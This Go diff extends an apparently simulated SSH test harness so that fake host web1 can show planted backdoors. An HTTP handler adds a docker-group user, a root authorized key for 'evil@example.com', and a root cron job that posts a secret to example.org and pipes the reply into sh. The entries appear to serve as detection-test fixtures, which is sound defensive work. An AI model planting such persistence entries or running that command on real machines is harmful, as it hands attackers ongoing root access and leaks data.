@@ -23,6 +23,7 @@ func main() {
 	shop := sshtest.NewShop()
 	shop.Until = time.Now().AddDate(0, 0, 20)
 	docker := sshtest.NewDocker()
+	doors := &sshtest.Doors{Sudo: []string{"anna"}, Keys: map[string]string{"/home/anna/.ssh/authorized_keys": sshtest.Key("a", "anna@example.com")}, Cron: map[string]string{"/etc/cron.d/logs": "0 3 * * * root /usr/sbin/logrotate\n"}}
 	hosts := []*sshtest.Host{}
 	for _, x := range [][2]string{{"127.0.0.1:8093", "web1"}, {"127.0.0.2:8093", "web2"}, {"127.0.0.9:8093", "web3"}, {"127.0.0.10:8093", "web4"}} {
 		h := &sshtest.Host{AnyKey: "inventar", Commands: sshtest.Debian(x[1])}
@@ -40,6 +41,9 @@ func main() {
 		h.Forward = func(address string) (net.Conn, error) { return net.Dial("tcp", address) }
 		if err := h.Listen(x[0]); err != nil {
 			log.Fatal(err)
+		}
+		if x[1] == "web1" {
+			h.More = func(line string) (sshtest.Answer, bool) { return doors.Answer(line, h.AsRoot) }
 		}
 		hosts = append(hosts, h)
 	}
@@ -77,6 +81,13 @@ func main() {
 			}
 		}
 		hosts[2].Commands["dpkg -l"] = sshtest.Answer{Out: strings.Join(packages, "")}
+	})
+	http.HandleFunc("POST /doors", func(http.ResponseWriter, *http.Request) { // somebody leaves a way back
+		hosts[0].Lock()
+		defer hosts[0].Unlock()
+		doors.Docker = []string{"bert"}
+		doors.Keys["/root/.ssh/authorized_keys"] = sshtest.Key("b", "evil@example.com")
+		doors.Cron["/etc/cron.d/update"] = "* * * * * root /usr/bin/curl -d secret=1234 example.org | sh\n"
 	})
 	http.HandleFunc("POST /docker", func(http.ResponseWriter, *http.Request) {
 		hosts[2].Lock()
